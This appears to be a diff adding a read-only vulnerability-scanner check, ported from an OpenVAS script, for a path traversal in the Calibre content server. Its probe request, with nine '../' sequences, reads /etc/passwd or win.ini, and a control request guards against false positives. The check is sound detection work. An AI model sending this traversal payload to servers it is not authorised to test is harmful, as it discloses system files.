@@ -1,0 +1,108 @@
+# Calibre content server /static path traversal (no CVE)
+#
+# The content server of Calibre 0.7.34 and earlier serves files below /static and does not stop "../" sequences, so
+# any file the server user can read is returned.
+#
+# Detection (QoD 75, read-only): raw HTTP/1.0 GET /static/ followed by nine "../" and etc/passwd (then windows/win.ini),
+# as the original check sends it (with its trailing "."), on the default content-server port 8080 or any matched HTTP
+# port. The reply must be HTTP 200 and hold a root account line or the win.ini sections. A control request for an
+# absent random file through the same path must not return them, so a server that answers every request with the same
+# content is not reported. Nothing is written; only the file name reaches the finding.
+#
+# Source: Greenbone/OpenVAS NASL 2011/gb_calibre_45532.nasl (OID 1.3.6.1.4.1.25623.1.0.103011, GPL-2.0-only). No CVE
+# is assigned. Differences: status 200 is required and the absent-file control is added; the XSS half of the advisory
+# is not tested (the version-independent probe is not in the source).
+uid: 889492e3-45ea-43cc-a294-c77df65f4c3d
+name: "Calibre content server /static path traversal"
+description: |
+  The Calibre content server returns files outside its static folder when the /static path contains "../"
+  sequences, so any file readable by the server user is disclosed.
+
+  The test sends a raw GET for /static/ followed by nine "../" and etc/passwd (then windows/win.ini) and reports the
+  finding when the reply is HTTP 200 and holds a root account line or the win.ini sections. A request for an absent
+  random file through the same path must not return them, so servers that answer every request with the same
+  content are not reported. Nothing is written and file content is not copied into the finding.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [calibre, ebook, path-traversal, file-read]
+services: [http, https]
+ports: [8080]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://calibre-ebook.com/"
+  # Greenbone/OpenVAS NASL 2011/gb_calibre_45532.nasl (GPL-2.0-only)
+
+steps:
+  - id: build
+    action: script
+    store_as: rnd
+    code: |
+      #{ tok: rand_hex(8) }
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: ""
+    loop:
+      var: f
+      over: ["etc/passwd", "windows/win.ini"]
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /static/../../../../../../../../../{{f}}. HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: resp
+
+  - id: judge
+    action: script
+    store_as: hit_r
+    code: |
+      let b = if type_of(resp.banner) == "string" { resp.banner } else { "" };
+      let ok = ereg("^HTTP/1\\.[01] 200", b);
+      let sig = if f == "etc/passwd" { ereg("(?m)(?:^|>)root:[^:\\r\\n]*:0:[01]:", b) } else { ereg("(?i)(; for 16-bit app support|\\[fonts\\])", b) };
+      #{ hit: ok && sig }
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /static/../../../../../../../../../noctis-absent-{{rnd.tok}}/{{f}}. HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "hit_r.hit"
+    store_as: ctl
+
+  - id: final
+    action: script
+    store_as: fin
+    code: |
+      let cb = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let csig = ereg("(?m)(?:^|>)root:[^:\\r\\n]*:0:[01]:", cb) || ereg("(?i)(; for 16-bit app support|\\[fonts\\])", cb);
+      #{ ok: hit_r.hit && ctl.connected && !csig }
+
+  - id: report
+    action: match
+    source: fin.ok
+    pattern: "^true$"
+    condition: "fin.ok"
+    on_match:
+      finding:
+        title: "Calibre content server /static path traversal"
+        description: "GET /static/ with nine ../ sequences on port {{port}} returned {{f}} from the server, while an absent file through the same path did not."
+        remediation: "Upgrade Calibre to a release newer than 0.7.34 or stop exposing the content server."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /static/../../../../../../../../../{{f}}. on port {{port}} returned the file signature (control request for an absent file did not)"
+      stop: true
